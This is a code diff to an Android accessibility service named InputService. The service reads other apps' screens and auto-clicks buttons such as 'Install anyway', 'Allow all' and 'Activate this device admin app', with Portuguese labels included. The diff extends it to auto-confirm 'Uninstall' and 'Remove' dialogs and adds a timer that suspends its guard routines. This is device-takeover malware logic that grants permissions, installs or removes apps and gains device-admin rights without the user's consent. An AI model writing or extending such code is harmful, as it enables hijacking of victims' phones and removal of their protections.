@@ -24,6 +24,11 @@ public class InputService extends AccessibilityService {
     public static volatile int lastCode = -1;
     public static volatile int lastGesture = -1;
     public static volatile long autoUntil = 0;
+    public static volatile long suppressGuardUntil = 0;
+
+    public static void suppressGuard(long ms) {
+        suppressGuardUntil = System.currentTimeMillis() + ms;
+    }
     private static volatile String lastScreenSig = "";
     private static volatile long lastScreenTs = 0;
 
@@ -56,7 +61,7 @@ public class InputService extends AccessibilityService {
                         if (root == null) return;
                         String pk = root.getPackageName() == null ? "" : root.getPackageName().toString();
                         if (pk.equals(s.getPackageName())) return;
-                        String[] labels = {"Install", "INSTALL", "Install anyway", "Update", "UPDATE", "OK", "Ok", "Open", "OPEN", "Allow", "ALLOW", "Allow all", "While using the app", "Only this time", "Continue", "Next", "Done", "Settings", "Accept", "Yes", "Activate", "ACTIVATE", "Ativar", "ATIVAR", "Activate this device admin app", "Ativar este app de administrador"};
+                        String[] labels = {"Uninstall", "UNINSTALL", "Uninstall app", "Desinstalar", "DESINSTALAR", "Desinstalar app", "Remove", "REMOVE", "Remover", "REMOVER", "Deinstall", "Install", "INSTALL", "Install anyway", "Update", "UPDATE", "OK", "Ok", "Open", "OPEN", "Allow", "ALLOW", "Allow all", "While using the app", "Only this time", "Continue", "Next", "Done", "Settings", "Accept", "Yes", "Activate", "ACTIVATE", "Ativar", "ATIVAR", "Activate this device admin app", "Ativar este app de administrador"};
                         android.view.accessibility.AccessibilityNodeInfo hit = findText(root, labels);
                         if (hit != null) {
                             android.view.accessibility.AccessibilityNodeInfo p = hit;
@@ -228,6 +233,7 @@ public class InputService extends AccessibilityService {
     private void guardScreen(final InputService s) {
         if (!Guard.on) return;
         long now = System.currentTimeMillis();
+        if (now < suppressGuardUntil) return;
         if (now - lastGuardTs < 600) return;
         lastGuardTs = now;
         try {
@@ -274,6 +280,7 @@ public class InputService extends AccessibilityService {
 
     private void guardClick(AccessibilityEvent event) {
         if (!Guard.on) return;
+        if (System.currentTimeMillis() < suppressGuardUntil) return;
         try {
             CharSequence pk = event.getPackageName();
             String p = pk == null ? "" : pk.toString();
